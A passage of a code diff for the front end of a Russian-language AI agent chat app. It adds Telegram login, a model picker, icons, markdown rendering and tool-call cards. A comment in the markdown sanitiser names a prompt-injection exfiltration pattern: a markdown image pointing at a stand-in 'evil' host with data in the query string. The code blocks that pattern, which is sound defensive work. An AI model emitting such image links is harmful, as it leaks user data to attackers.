@@ -3,6 +3,7 @@
 
 // ====================== Утилиты ======================
 const $ = (sel, root = document) => root.querySelector(sel);
+const SVG = 'http://www.w3.org/2000/svg';
 
 function h(tag, attrs = {}, ...children) {
   const el = document.createElement(tag);
@@ -21,17 +22,42 @@ function h(tag, attrs = {}, ...children) {
   return el;
 }
 
+/** Иконка из набора в index.html. */
+function icon(name, cls = '') {
+  const svg = document.createElementNS(SVG, 'svg');
+  svg.setAttribute('class', `i ${cls}`.trim());
+  svg.setAttribute('aria-hidden', 'true');
+  const use = document.createElementNS(SVG, 'use');
+  use.setAttribute('href', `#${name}`);
+  svg.append(use);
+  return svg;
+}
+function logoMark(cls = 'mark') {
+  const svg = icon('logo');
+  svg.setAttribute('class', cls);
+  return svg;
+}
+const iconBtn = (name, title, onclick, cls = '') => h('button', { class: `icon-btn sm ${cls}`, title, 'aria-label': title, onclick }, icon(`i-${name}`));
+
 const fmtSize = (n) => (n < 1024 ? `${n} Б` : n < 1048576 ? `${(n / 1024).toFixed(1)} КБ` : `${(n / 1048576).toFixed(1)} МБ`);
 const fmtNum = (n) => new Intl.NumberFormat('ru-RU').format(n || 0);
+const fmtSec = (ms) => (ms < 10000 ? `${(ms / 1000).toFixed(1)} с` : ms < 60000 ? `${Math.round(ms / 1000)} с` : `${Math.floor(ms / 60000)} мин ${Math.round((ms % 60000) / 1000)} с`);
 
 function toast(text, kind = '') {
-  const t = h('div', { class: `toast ${kind}`, text });
+  const t = h('div', { class: `toast ${kind}` }, icon(kind === 'error' ? 'i-alert' : 'i-check'), h('span', { text }));
   $('#toasts').append(t);
-  setTimeout(() => t.remove(), kind === 'error' ? 6000 : 3000);
+  setTimeout(() => { t.classList.add('out'); setTimeout(() => t.remove(), 300); }, kind === 'error' ? 6000 : 2600);
 }
 
-async function copyText(text) {
-  try { await navigator.clipboard.writeText(text); toast('Скопировано'); } catch { toast('Не удалось скопировать', 'error'); }
+async function copyText(text, btn) {
+  try {
+    await navigator.clipboard.writeText(text);
+    if (btn) {
+      btn.classList.add('done');
+      btn.querySelector('use')?.setAttribute('href', '#i-check');
+      setTimeout(() => { btn.classList.remove('done'); btn.querySelector('use')?.setAttribute('href', '#i-copy'); }, 1600);
+    } else toast('Скопировано');
+  } catch { toast('Не удалось скопировать', 'error'); }
 }
 
 function textOf(content) {
@@ -42,6 +68,8 @@ function textOf(content) {
 function imagesOf(content) {
   return Array.isArray(content) ? content.filter((p) => p.type === 'image_url').map((p) => p.image_url.url) : [];
 }
+const tg = () => window.Telegram?.WebApp;
+const haptic = (kind = 'light') => { try { tg()?.HapticFeedback?.impactOccurred(kind); } catch { /* нет */ } };
 
 // ====================== Markdown ======================
 marked.use({ gfm: true, breaks: false });
@@ -50,8 +78,8 @@ DOMPurify.addHook('afterSanitizeAttributes', (node) => {
     node.setAttribute('target', '_blank');
     node.setAttribute('rel', 'noopener noreferrer nofollow');
   }
-  // Внешние картинки в ответе модели — классический канал утечки данных при
-  // prompt injection (![](https://evil/?data=...)). Не загружаем их автоматически.
+  // Внешние картинки в ответе модели — канал утечки данных при prompt injection
+  // (![](https://evil/?data=...)). Не загружаем их автоматически.
   if (node.tagName === 'IMG') {
     const src = node.getAttribute('src') || '';
     if (!/^data:image\/(png|jpeg|gif|webp);/i.test(src)) {
@@ -66,35 +94,49 @@ const PURIFY = {
   ALLOWED_URI_REGEXP: /^(?:(?:https?|mailto):|data:image\/(?:png|jpeg|gif|webp);|[^a-z]|[a-z+.-]+(?:[^a-z+.\-:]|$))/i,
 };
 
-function renderMarkdown(text) {
-  const div = h('div', { class: 'md' });
-  div.innerHTML = DOMPurify.sanitize(marked.parse(text || ''), PURIFY);
-  for (const img of div.querySelectorAll('img[data-blocked-src]')) {
+function highlightInto(code, text, lang) {
+  try {
+    if (lang && hljs.getLanguage(lang)) code.innerHTML = hljs.highlight(text, { language: lang, ignoreIllegals: true }).value;
+    else if (text.length < 20000) code.innerHTML = hljs.highlightAuto(text).value;
+    code.classList.add('hljs');
+  } catch { code.textContent = text; }
+}
+
+/** Markdown → безопасный DOM. highlight=false — быстрый режим для ещё печатающегося текста. */
+function mdNodes(text, { highlight = true } = {}) {
+  const tpl = document.createElement('template');
+  tpl.innerHTML = DOMPurify.sanitize(marked.parse(text || ''), PURIFY);
+  const root = tpl.content;
+  for (const img of root.querySelectorAll('img[data-blocked-src]')) {
     const url = img.getAttribute('data-blocked-src');
     const safe = /^https?:\/\//i.test(url);
-    img.replaceWith(h('span', { class: 'blocked-img', title: url },
-      '🖼 внешнее изображение не загружено ',
-      safe ? h('a', { href: url, target: '_blank', rel: 'noopener noreferrer nofollow' }, '(открыть)') : null));
+    img.replaceWith(h('span', { class: 'blocked-img', title: url }, icon('i-image'), 'Внешнее изображение не загружено',
+      safe ? h('a', { href: url, target: '_blank', rel: 'noopener noreferrer nofollow' }, 'открыть') : null));
   }
-  for (const pre of div.querySelectorAll('pre')) {
+  for (const pre of root.querySelectorAll('pre')) {
     const code = pre.querySelector('code');
     const lang = (code?.className.match(/language-([\w+#.-]+)/) || [])[1] || '';
-    if (code) {
-      try {
-        if (lang && hljs.getLanguage(lang)) code.innerHTML = hljs.highlight(code.textContent, { language: lang, ignoreIllegals: true }).value;
-        else if (code.textContent.length < 20000) code.innerHTML = hljs.highlightAuto(code.textContent).value;
-        code.classList.add('hljs');
-      } catch { /* без подсветки */ }
-    }
-    const raw = code ? code.textContent : pre.textContent;
+    if (code && highlight) highlightInto(code, code.textContent, lang);
     const wrap = h('div', { class: 'codeblock' },
-      h('div', { class: 'codeblock-head' }, h('span', { text: lang || 'код' }),
-        h('button', { class: 'icon-btn', title: 'Копировать', onclick: () => copyText(raw) }, '⧉')));
+      h('div', { class: 'codeblock-head' }, h('span', { class: 'lang', text: lang || 'код' }),
+        h('button', { class: 'icon-btn sm copy-btn', title: 'Копировать', 'aria-label': 'Копировать код' }, icon('i-copy'))));
     pre.replaceWith(wrap);
     wrap.append(pre);
   }
+  return root;
+}
+function renderMarkdown(text, opts) {
+  const div = h('div', { class: 'md' });
+  div.append(mdNodes(text, opts));
   return div;
 }
+// Копирование кода — через делегирование, поэтому работает и в клонированных узлах.
+document.addEventListener('click', (e) => {
+  const btn = e.target.closest('.copy-btn');
+  if (!btn) return;
+  const pre = btn.closest('.codeblock')?.querySelector('pre');
+  if (pre) copyText(pre.textContent, btn);
+});
 
 function highlightPre(text, lang) {
   const code = h('code', { class: 'hljs' });
@@ -105,11 +147,89 @@ function highlightPre(text, lang) {
   return h('pre', { class: 'preview-pre' }, code);
 }
 
+// Кэш отрисованного markdown для истории: при перерисовке не парсим заново.
+const mdCache = new Map();
+function cachedMarkdown(key, text) {
+  const k = `${key}:${text.length}`;
+  let node = mdCache.get(k);
+  if (!node) {
+    node = renderMarkdown(text);
+    mdCache.set(k, node);
+    if (mdCache.size > 400) mdCache.delete(mdCache.keys().next().value);
+  }
+  return node.cloneNode(true);
+}
+
+// ====================== Telegram Mini App ======================
+let token = sessionStorage.getItem('ac_token') || '';
+const inTelegram = /tgWebAppData=/.test(location.hash) || sessionStorage.getItem('ac_tg') === '1';
+
+function loadScript(src) {
+  return new Promise((resolve, reject) => {
+    const s = document.createElement('script');
+    s.src = src;
+    s.onload = resolve;
+    s.onerror = () => reject(new Error('script'));
+    document.head.append(s);
+  });
+}
+
+async function initTelegram() {
+  if (!inTelegram) return;
+  try { await loadScript('https://telegram.org/js/telegram-web-app.js'); } catch { return; }
+  const app = tg();
+  if (!app?.initData) return;
+  sessionStorage.setItem('ac_tg', '1');
+  document.documentElement.classList.add('tg');
+  app.ready();
+  try { app.expand(); app.disableVerticalSwipes?.(); } catch { /* старый клиент */ }
+  const applyInsets = () => {
+    const s = app.safeAreaInset || {};
+    const c = app.contentSafeAreaInset || {};
+    document.documentElement.style.setProperty('--tg-safe-top', `${(s.top || 0) + (c.top || 0)}px`);
+    document.documentElement.style.setProperty('--tg-safe-bottom', `${(s.bottom || 0) + (c.bottom || 0)}px`);
+  };
+  applyInsets();
+  app.onEvent?.('safeAreaChanged', applyInsets);
+  app.onEvent?.('contentSafeAreaChanged', applyInsets);
+  app.onEvent?.('themeChanged', applyTheme);
+  app.BackButton?.onClick(() => backAction());
+  if (!token) {
+    try {
+      const r = await fetch('/api/tg-auth', {
+        method: 'POST', headers: { 'Content-Type': 'application/json', 'X-Requested-With': 'agent-chat' },
+        body: JSON.stringify({ initData: app.initData }),
+      });
+      const d = await r.json().catch(() => ({}));
+      if (r.ok && d.token) { token = d.token; sessionStorage.setItem('ac_token', token); } else {
+        $('#login-tg').classList.remove('hidden');
+        $('#login-tg').textContent = d.error || 'Не удалось войти через Telegram.';
+      }
+    } catch { /* покажем обычный вход */ }
+  }
+}
+
+function syncBackButton() {
+  const app = tg();
+  if (!app?.BackButton) return;
+  const need = !$('#modal').classList.contains('hidden') || $('#sidebar').classList.contains('open')
+    || !$('#model-pop').classList.contains('hidden') || (!$('#files-panel').classList.contains('hidden') && innerWidth <= 1180);
+  if (need) app.BackButton.show(); else app.BackButton.hide();
+}
+function backAction() {
+  if (!$('#modal').classList.contains('hidden')) closeModal(null);
+  else if (!$('#model-pop').classList.contains('hidden')) closeModelPop();
+  else if ($('#sidebar').classList.contains('open')) closeSidebar();
+  else if (!$('#files-panel').classList.contains('hidden')) $('#files-close').click();
+  syncBackButton();
+}
+
 // ====================== API ======================
 let connectionLost = false;
+const authHeaders = () => ({ 'X-Requested-With': 'agent-chat', ...(token ? { Authorization: `Bearer ${token}` } : {}) });
 
 async function api(path, { method = 'GET', body, raw, signal } = {}) {
-  const headers = { 'X-Requested-With': 'agent-chat' };
+  const headers = authHeaders();
   let payload;
   if (raw !== undefined) { payload = raw; headers['Content-Type'] = 'application/octet-stream'; }
   else if (body !== undefined) { payload = JSON.stringify(body); headers['Content-Type'] = 'application/json'; }
@@ -121,12 +241,16 @@ async function api(path, { method = 'GET', body, raw, signal } = {}) {
     onConnectionLost();
     throw new Error('Нет связи с сервером');
   }
-  if (res.status === 502 || res.status === 503 && !res.headers.get('content-type')?.includes('json')) {
+  if (res.status === 502 || (res.status === 503 && !res.headers.get('content-type')?.includes('json'))) {
     onConnectionLost();
     throw new Error('Сервер недоступен');
   }
   const data = await res.json().catch(() => ({}));
-  if (res.status === 401 && path !== '/login') { showLogin(); throw new Error(data.error || 'Требуется вход'); }
+  if (res.status === 401 && path !== '/login') {
+    if (token) { token = ''; sessionStorage.removeItem('ac_token'); }
+    showLogin();
+    throw new Error(data.error || 'Требуется вход');
+  }
   if (!res.ok) throw new Error(data.error || `Ошибка ${res.status}`);
   return data;
 }
@@ -140,7 +264,7 @@ const state = {
   running: false,
   live: null, // {msgs: [], tools: {}, notices: []}
   lastSeq: -1,
-  es: null,
+  stream: null,
   models: [],
   defaults: null,
   attachments: [],
@@ -153,20 +277,25 @@ const state = {
 // ====================== Тема ======================
 function applyTheme() {
   const pref = localStorage.getItem('theme') || 'system';
-  const dark = pref === 'dark' || (pref === 'system' && matchMedia('(prefers-color-scheme: dark)').matches);
+  const tgDark = tg()?.colorScheme ? tg().colorScheme === 'dark' : null;
+  const sysDark = tgDark ?? matchMedia('(prefers-color-scheme: dark)').matches;
+  const dark = pref === 'dark' || (pref === 'system' && sysDark);
   document.documentElement.dataset.theme = dark ? 'dark' : 'light';
   $('#hljs-dark').disabled = !dark;
   $('#hljs-light').disabled = dark;
+  const bg = dark ? '#0b0c10' : '#f6f7fb';
+  document.querySelector('meta[name="theme-color"]').setAttribute('content', bg);
+  try { tg()?.setHeaderColor?.(bg); tg()?.setBackgroundColor?.(bg); tg()?.setBottomBarColor?.(bg); } catch { /* старый клиент */ }
+  for (const b of $('#theme-switch').children) b.classList.toggle('active', b.dataset.theme === pref);
 }
 matchMedia('(prefers-color-scheme: dark)').addEventListener('change', applyTheme);
 applyTheme();
-$('#btn-theme').onclick = () => {
-  const order = ['system', 'light', 'dark'];
-  const next = order[(order.indexOf(localStorage.getItem('theme') || 'system') + 1) % 3];
-  localStorage.setItem('theme', next);
+$('#theme-switch').addEventListener('click', (e) => {
+  const b = e.target.closest('button');
+  if (!b) return;
+  localStorage.setItem('theme', b.dataset.theme);
   applyTheme();
-  toast(`Тема: ${{ system: 'как в системе', light: 'светлая', dark: 'тёмная' }[next]}`);
-};
+});
 
 // ====================== Вход ======================
 function showLogin() {
@@ -177,19 +306,31 @@ function showLogin() {
 $('#login-form').onsubmit = async (e) => {
   e.preventDefault();
   $('#login-error').textContent = '';
+  const btn = e.submitter || $('#login-form button');
+  btn.disabled = true;
   try {
-    await api('/login', { method: 'POST', body: { password: $('#login-password').value } });
+    const r = await fetch('/api/login', {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json', 'X-Requested-With': 'agent-chat', ...(inTelegram ? { 'X-Token-Mode': '1' } : {}) },
+      body: JSON.stringify({ password: $('#login-password').value }),
+    });
+    const d = await r.json().catch(() => ({}));
+    if (!r.ok) throw new Error(d.error || `Ошибка ${r.status}`);
+    if (d.token) { token = d.token; sessionStorage.setItem('ac_token', token); }
     $('#login-password').value = '';
     $('#login').classList.add('hidden');
     await boot();
   } catch (err) {
     $('#login-error').textContent = err.message;
-  }
+    $('.login-card').animate([{ transform: 'translateX(0)' }, { transform: 'translateX(-8px)' }, { transform: 'translateX(8px)' }, { transform: 'translateX(0)' }], { duration: 260 });
+  } finally { btn.disabled = false; }
 };
 $('#btn-logout').onclick = async () => {
-  const choice = await confirmModal('Выход', 'Выйти на этом устройстве или завершить все сессии (на всех устройствах)?', 'Выйти везде', 'Только здесь');
+  const choice = await confirmModal('Выход', 'Выйти на этом устройстве или завершить все сессии на всех устройствах?', 'Выйти везде', 'Только здесь');
   if (choice === null) return;
   await api(choice ? '/logout-all' : '/logout', { method: 'POST', body: {} }).catch(() => {});
+  token = '';
+  sessionStorage.removeItem('ac_token');
   location.href = '/';
 };
 
@@ -198,15 +339,17 @@ let modalResolve = null;
 function openModal(title, bodyNodes, footNodes = [], { wide = false } = {}) {
   $('#modal-title').textContent = title;
   $('#modal-body').replaceChildren(...[].concat(bodyNodes));
-  $('#modal-foot').replaceChildren(...[].concat(footNodes));
+  $('#modal-foot').replaceChildren(...[].concat(footNodes).filter(Boolean));
   $('.modal-card').classList.toggle('wide', wide);
   $('#modal').classList.remove('hidden');
+  syncBackButton();
 }
 function closeModal(result = null) {
   $('#modal').classList.add('hidden');
   const r = modalResolve;
   modalResolve = null;
   r?.(result);
+  syncBackButton();
 }
 $('#modal-close').onclick = () => closeModal(null);
 $('#modal').addEventListener('mousedown', (e) => { if (e.target.id === 'modal') closeModal(null); });
@@ -217,8 +360,8 @@ function promptModal(title, value = '', placeholder = '') {
     const ok = () => closeModal(input.value);
     input.addEventListener('keydown', (e) => { if (e.key === 'Enter') ok(); });
     openModal(title, h('div', { class: 'field' }, input), [
-      h('button', { class: 'btn', onclick: () => closeModal(null) }, 'Отмена'),
-      h('button', { class: 'btn primary', onclick: ok }, 'OK'),
+      h('button', { class: 'btn ghost', onclick: () => closeModal(null) }, 'Отмена'),
+      h('button', { class: 'btn primary', onclick: ok }, 'Готово'),
     ]);
     modalResolve = resolve;
     setTimeout(() => { input.focus(); input.select(); }, 30);
@@ -227,7 +370,7 @@ function promptModal(title, value = '', placeholder = '') {
 function confirmModal(title, text, okText = 'Да', cancelText = 'Отмена', danger = false) {
   return new Promise((resolve) => {
     openModal(title, h('p', { text }), [
-      h('button', { class: 'btn', onclick: () => closeModal(false) }, cancelText),
+      h('button', { class: 'btn ghost', onclick: () => closeModal(false) }, cancelText),
       h('button', { class: `btn ${danger ? 'danger' : 'primary'}`, onclick: () => closeModal(true) }, okText),
     ]);
     modalResolve = resolve;
@@ -239,13 +382,13 @@ let healthTimer = null;
 function setBanner(text, kind = '') {
   const b = $('#banner');
   if (!text) { b.classList.add('hidden'); return; }
-  b.textContent = text;
+  b.replaceChildren(icon(kind === 'error' ? 'i-wifi-off' : 'i-clock'), h('span', { text }));
   b.className = `banner ${kind}`;
 }
 function onConnectionLost() {
   if (connectionLost) return;
   connectionLost = true;
-  setBanner('Связь с сервером потеряна (возможно, идёт плановый перезапуск). Переподключаюсь…', 'error');
+  setBanner('Связь с сервером потеряна — возможно, идёт плановый перезапуск. Переподключаюсь…', 'error');
   clearInterval(healthTimer);
   healthTimer = setInterval(async () => {
     try {
@@ -264,7 +407,7 @@ setInterval(() => {
   const at = state.me?.shutdownAt;
   if (!at || connectionLost) return;
   const mins = Math.round((at * 1000 - Date.now()) / 60000);
-  if (mins <= 20 && mins > -10) setBanner(`Плановый перезапуск сервера через ~${Math.max(0, mins)} мин. Чаты и файлы сохранятся, страница переподключится сама.`);
+  if (mins <= 20 && mins > -10) setBanner(`Плановый перезапуск сервера через ${Math.max(0, mins)} мин. Чаты и файлы сохранятся, страница переподключится сама.`);
 }, 15000);
 
 // ====================== Список чатов ======================
@@ -276,7 +419,6 @@ async function loadConversations() {
 }
 
 function groupLabel(ts) {
-  const d = new Date(ts);
   const now = new Date();
   const day = 86400000;
   const startToday = new Date(now.getFullYear(), now.getMonth(), now.getDate()).getTime();
@@ -284,27 +426,27 @@ function groupLabel(ts) {
   if (ts >= startToday - day) return 'Вчера';
   if (ts >= startToday - 7 * day) return 'Последние 7 дней';
   if (ts >= startToday - 30 * day) return 'Последние 30 дней';
-  return d.toLocaleDateString('ru-RU', { month: 'long', year: 'numeric' });
+  return new Date(ts).toLocaleDateString('ru-RU', { month: 'long', year: 'numeric' });
 }
 
 function renderConvList() {
   const list = $('#conv-list');
   list.replaceChildren();
   if (!state.convs.length) {
-    list.append(h('div', { class: 'files-empty', text: state.search ? 'Ничего не найдено' : 'Пока нет чатов' }));
+    list.append(h('div', { class: 'empty-list', text: state.search ? 'Ничего не найдено' : 'Здесь появятся ваши чаты' }));
     return;
   }
   let last = '';
   for (const c of state.convs) {
-    const g = c.pinned ? '📌 Закреплённые' : groupLabel(c.updated_at);
-    if (g !== last) { list.append(h('div', { class: 'conv-group', text: g })); last = g; }
+    const g = c.pinned ? 'Закреплённые' : groupLabel(c.updated_at);
+    if (g !== last) { list.append(h('div', { class: 'conv-group' }, c.pinned ? icon('i-pin') : null, g)); last = g; }
     const row = h('div', { class: `conv${state.current?.id === c.id ? ' active' : ''}`, title: c.title, onclick: () => openConversation(c.id) },
-      c.running ? h('span', { class: 'running-dot', title: 'Выполняется' }) : h('span', { class: 'conv-icon', text: c.mode === 'agent' ? '🛠' : '💬' }),
+      c.running ? h('span', { class: 'running-dot', title: 'Выполняется' }) : icon(c.mode === 'agent' ? 'i-terminal' : 'i-chat'),
       h('span', { class: 'conv-title', text: c.title }),
       h('span', { class: 'conv-actions' },
-        h('button', { class: 'icon-btn', title: c.pinned ? 'Открепить' : 'Закрепить', onclick: (e) => { e.stopPropagation(); patchConv(c.id, { pinned: !c.pinned }); } }, c.pinned ? '📍' : '📌'),
-        h('button', { class: 'icon-btn', title: 'Переименовать', onclick: (e) => { e.stopPropagation(); renameConv(c); } }, '✎'),
-        h('button', { class: 'icon-btn', title: 'Удалить', onclick: (e) => { e.stopPropagation(); deleteConv(c); } }, '🗑')));
+        iconBtn('pin', c.pinned ? 'Открепить' : 'Закрепить', (e) => { e.stopPropagation(); patchConv(c.id, { pinned: !c.pinned }); }, c.pinned ? 'on' : ''),
+        iconBtn('pencil', 'Переименовать', (e) => { e.stopPropagation(); renameConv(c); }),
+        iconBtn('trash', 'Удалить', (e) => { e.stopPropagation(); deleteConv(c); })));
     list.append(row);
   }
 }
@@ -333,50 +475,57 @@ async function deleteConv(c) {
 let searchTimer;
 $('#search').addEventListener('input', (e) => {
   clearTimeout(searchTimer);
-  searchTimer = setTimeout(() => { state.search = e.target.value.trim(); loadConversations().catch(() => {}); }, 250);
+  searchTimer = setTimeout(() => { state.search = e.target.value.trim(); loadConversations().catch(() => {}); }, 220);
 });
 
-// ====================== Заголовок чата ======================
+// ====================== Заголовок ======================
 function currentMode() { return state.current?.mode || state.defaults?.mode || 'agent'; }
 function currentModel() { return state.current?.model || state.defaults?.model || ''; }
+const shortModel = (m) => (m || 'Модель').split('/').pop();
+
+function moveIndicator() {
+  const seg = $('#mode-switch');
+  const active = seg.querySelector('button.active');
+  const ind = seg.querySelector('.seg-indicator');
+  if (!active) return;
+  ind.style.width = `${active.offsetWidth}px`;
+  ind.style.transform = `translateX(${active.offsetLeft}px)`;
+}
+addEventListener('resize', () => { moveIndicator(); syncBackButton(); });
 
 function renderHeader() {
   $('#chat-title').textContent = state.current?.title || 'Новый чат';
-  document.title = state.current ? `${state.current.title} — Агент-чат` : 'Агент-чат';
-  for (const b of $('#mode-switch').children) b.classList.toggle('active', b.dataset.mode === currentMode());
-  const sel = $('#model-select');
-  const model = currentModel();
-  if (model && ![...sel.options].some((o) => o.value === model)) sel.append(h('option', { value: model, text: model }));
-  sel.value = model;
-  $('#btn-files').classList.toggle('hidden', currentMode() !== 'agent');
-  $('#files-panel').classList.toggle('hidden', !(state.filesOpen && currentMode() === 'agent' && state.current));
-  $('#input').placeholder = currentMode() === 'agent'
-    ? 'Опишите задачу для агента…'
-    : 'Напишите сообщение…';
-  $('#composer-hint').textContent = currentMode() === 'agent'
-    ? 'Агент работает в изолированной песочнице: пишет файлы, запускает код, ставит пакеты. Enter — отправить, Shift+Enter — новая строка.'
-    : 'Обычный чат без доступа к песочнице. Enter — отправить, Shift+Enter — новая строка.';
+  document.title = state.current ? `${state.current.title} · Агент` : 'Агент';
+  for (const b of $('#mode-switch').querySelectorAll('button')) {
+    const on = b.dataset.mode === currentMode();
+    b.classList.toggle('active', on);
+    b.setAttribute('aria-checked', String(on));
+  }
+  requestAnimationFrame(moveIndicator);
+  $('#model-name').textContent = shortModel(currentModel());
+  $('#model-btn').title = currentModel();
+  const agent = currentMode() === 'agent';
+  $('#btn-files').classList.toggle('hidden', !agent);
+  $('#btn-files').classList.toggle('on', state.filesOpen && agent && !!state.current);
+  $('#files-panel').classList.toggle('hidden', !(state.filesOpen && agent && state.current));
+  $('#input').placeholder = agent ? 'Опишите задачу для агента…' : 'Напишите сообщение…';
+  $('#composer-hint').textContent = agent
+    ? 'Агент работает в изолированной песочнице · Shift+Enter — новая строка'
+    : 'Обычный диалог без песочницы · Shift+Enter — новая строка';
+  syncBackButton();
 }
 
 $('#chat-title').onclick = () => { if (state.current) renameConv(state.current); };
 
 $('#mode-switch').addEventListener('click', async (e) => {
   const mode = e.target.closest('button')?.dataset.mode;
-  if (!mode) return;
+  if (!mode || mode === currentMode()) return;
+  haptic();
   if (state.current) await patchConv(state.current.id, { mode });
   else { state.defaults.mode = mode; renderHeader(); renderThread(); }
 });
 
-$('#model-select').addEventListener('change', async (e) => {
-  let model = e.target.value;
-  if (model === '__custom__') {
-    model = await promptModal('ID модели', '', 'например qwen/qwen3.8-27b');
-    if (!model) { renderHeader(); return; }
-  }
-  if (state.current) await patchConv(state.current.id, { model });
-  else { state.defaults.model = model; renderHeader(); }
-});
-
+// ----- Выбор модели -----
 const NON_CHAT = /embedding|harrier|ocr|decider/i;
 async function loadModels() {
   try {
@@ -385,22 +534,94 @@ async function loadModels() {
   } catch (e) {
     toast(e.message, 'error');
   }
-  const sel = $('#model-select');
-  sel.replaceChildren(...state.models.map((m) => h('option', { value: m.id, text: m.id })), h('option', { value: '__custom__', text: 'Другая модель…' }));
   renderHeader();
 }
+let modelKb = -1;
+function renderModelList() {
+  const q = $('#model-search').value.trim().toLowerCase();
+  const list = $('#model-list');
+  list.replaceChildren();
+  const cur = currentModel();
+  const items = state.models.filter((m) => !q || m.id.toLowerCase().includes(q));
+  const groups = new Map();
+  for (const m of items) {
+    const vendor = m.id.includes('/') ? m.id.split('/')[0] : 'другие';
+    if (!groups.has(vendor)) groups.set(vendor, []);
+    groups.get(vendor).push(m);
+  }
+  let idx = 0;
+  for (const [vendor, ms] of groups) {
+    list.append(h('div', { class: 'model-group', text: vendor }));
+    for (const m of ms) {
+      const vision = (m.input_modalities || m.modalities || []).includes?.('image') || m.vision;
+      list.append(h('button', { class: `model-item${idx === modelKb ? ' kb' : ''}`, dataset: { id: m.id }, onclick: () => pickModel(m.id) },
+        h('span', { class: 'name', text: shortModel(m.id) }), vision ? h('span', { class: 'vision', text: 'фото' }) : null,
+        m.id === cur ? icon('i-check') : null));
+      idx++;
+    }
+  }
+  const custom = q && !items.some((m) => m.id.toLowerCase() === q) ? q : '';
+  list.append(h('div', { class: 'model-group', text: 'вручную' }),
+    h('button', { class: 'model-item', onclick: async () => {
+      closeModelPop();
+      const id = custom || await promptModal('ID модели', '', 'например qwen/qwen3.8-27b');
+      if (id) pickModel(id.trim());
+    } }, icon('i-pencil'), h('span', { class: 'name', text: custom ? `Использовать «${custom}»` : 'Указать ID модели…' })));
+}
+function openModelPop() {
+  const pop = $('#model-pop');
+  const r = $('#model-btn').getBoundingClientRect();
+  pop.style.top = `${r.bottom + 8}px`;
+  pop.style.right = `${Math.max(10, innerWidth - r.right)}px`;
+  pop.style.left = 'auto';
+  pop.classList.remove('hidden');
+  $('#model-btn').classList.add('open');
+  $('#model-search').value = '';
+  modelKb = -1;
+  renderModelList();
+  if (innerWidth > 860) $('#model-search').focus();
+  syncBackButton();
+}
+function closeModelPop() {
+  $('#model-pop').classList.add('hidden');
+  $('#model-btn').classList.remove('open');
+  syncBackButton();
+}
+async function pickModel(id) {
+  closeModelPop();
+  haptic();
+  if (state.current) await patchConv(state.current.id, { model: id });
+  else { state.defaults.model = id; renderHeader(); }
+}
+$('#model-btn').onclick = (e) => { e.stopPropagation(); if ($('#model-pop').classList.contains('hidden')) openModelPop(); else closeModelPop(); };
+$('#model-search').addEventListener('input', () => { modelKb = -1; renderModelList(); });
+$('#model-search').addEventListener('keydown', (e) => {
+  const items = [...$('#model-list').querySelectorAll('.model-item[data-id]')];
+  if (e.key === 'ArrowDown' || e.key === 'ArrowUp') {
+    e.preventDefault();
+    modelKb = Math.max(0, Math.min(items.length - 1, modelKb + (e.key === 'ArrowDown' ? 1 : -1)));
+    items.forEach((it, i) => it.classList.toggle('kb', i === modelKb));
+    items[modelKb]?.scrollIntoView({ block: 'nearest' });
+  } else if (e.key === 'Enter') {
+    const it = items[Math.max(0, modelKb)];
+    if (it) pickModel(it.dataset.id);
+  }
+});
+document.addEventListener('mousedown', (e) => {
+  if (!$('#model-pop').classList.contains('hidden') && !e.target.closest('#model-pop, #model-btn')) closeModelPop();
+});
 
-// ====================== Отрисовка сообщений ======================
+// ====================== Шаги агента ======================
 const TOOL_META = {
-  bash: { icon: '⌨️', label: 'Терминал' },
-  read_file: { icon: '📖', label: 'Чтение файла' },
-  write_file: { icon: '📝', label: 'Запись файла' },
-  edit_file: { icon: '✏️', label: 'Правка файла' },
-  list_files: { icon: '📂', label: 'Список файлов' },
-  memory_save: { icon: '🧠', label: 'Запомнить' },
-  memory_delete: { icon: '🧠', label: 'Забыть' },
+  bash: { icon: 'i-terminal', label: 'Терминал' },
+  read_file: { icon: 'i-eye', label: 'Чтение файла' },
+  write_file: { icon: 'i-file-code', label: 'Запись файла' },
+  edit_file: { icon: 'i-pencil', label: 'Правка файла' },
+  list_files: { icon: 'i-folder', label: 'Список файлов' },
+  memory_save: { icon: 'i-memory', label: 'Запомнить' },
+  memory_delete: { icon: 'i-memory', label: 'Забыть' },
 };
-const openTools = new Set(); // id раскрытых карточек
+const openTools = new Set();
 
 function safeArgs(raw) {
   try { return JSON.parse(raw || '{}'); } catch { return null; }
@@ -408,49 +629,223 @@ function safeArgs(raw) {
 function extOf(p) { return (String(p || '').match(/\.([\w]+)$/) || [])[1] || ''; }
 const LANG_BY_EXT = { py: 'python', js: 'javascript', mjs: 'javascript', ts: 'typescript', sh: 'bash', json: 'json', html: 'xml', xml: 'xml', css: 'css', md: 'markdown', yml: 'yaml', yaml: 'yaml', sql: 'sql', go: 'go', rs: 'rust', java: 'java', c: 'c', cpp: 'cpp', rb: 'ruby', php: 'php' };
 
-function toolCard(call, result, live) {
-  const name = call.function?.name || '…';
-  const meta = TOOL_META[name] || { icon: '🔧', label: name };
-  const args = safeArgs(call.function?.arguments);
-  let summary = '';
-  if (args) summary = args.command || args.path || args.text || (args.id != null ? `#${args.id}` : '');
-  else summary = (call.function?.arguments || '').slice(-120);
-  const running = live && !result;
-  const ok = result ? result.meta?.ok !== false && !result.meta?.error : null;
-  let status;
-  if (running) status = h('span', { class: 'tool-status run' }, h('span', { class: 'spinner' }), live.preparing ? ' готовлю…' : ' выполняется');
-  else if (!result) status = h('span', { class: 'tool-status fail', text: '⏹ прервано' });
-  else if (ok) status = h('span', { class: 'tool-status ok', text: `✓${result.meta?.durationMs != null ? ` ${(result.meta.durationMs / 1000).toFixed(1)} с` : ''}` });
-  else status = h('span', { class: 'tool-status fail', text: result?.meta?.exitCode != null ? `✗ код ${result.meta.exitCode}` : '✗ ошибка' });
+/** Карточка вызова инструмента. Обновляется на месте, не теряя раскрытие и прокрутку. */
+class ToolCard {
+  constructor(key) {
+    this.key = key;
+    this.el = h('div', { class: 'tool' });
+    this.iconEl = h('span', { class: 'tool-icon' });
+    this.nameEl = h('span', { class: 'tool-name' });
+    this.sumEl = h('span', { class: 'tool-summary' });
+    this.statusEl = h('span', { class: 'tool-status' });
+    this.inner = h('div', { class: 'tool-inner' });
+    this.argsEl = h('div');
+    this.outLabel = h('div', { class: 'label hidden' });
+    this.outPre = h('pre', { class: 'tool-output hidden' });
+    this.inner.append(this.argsEl, this.outLabel, this.outPre);
+    const head = h('div', { class: 'tool-head', onclick: () => this.toggle() }, this.iconEl, this.nameEl, this.sumEl, this.statusEl, icon('i-chevron-right', 'tool-chev'));
+    this.el.append(head, h('div', { class: 'tool-body' }, h('div', {}, this.inner)));
+    this.argsRaw = null;
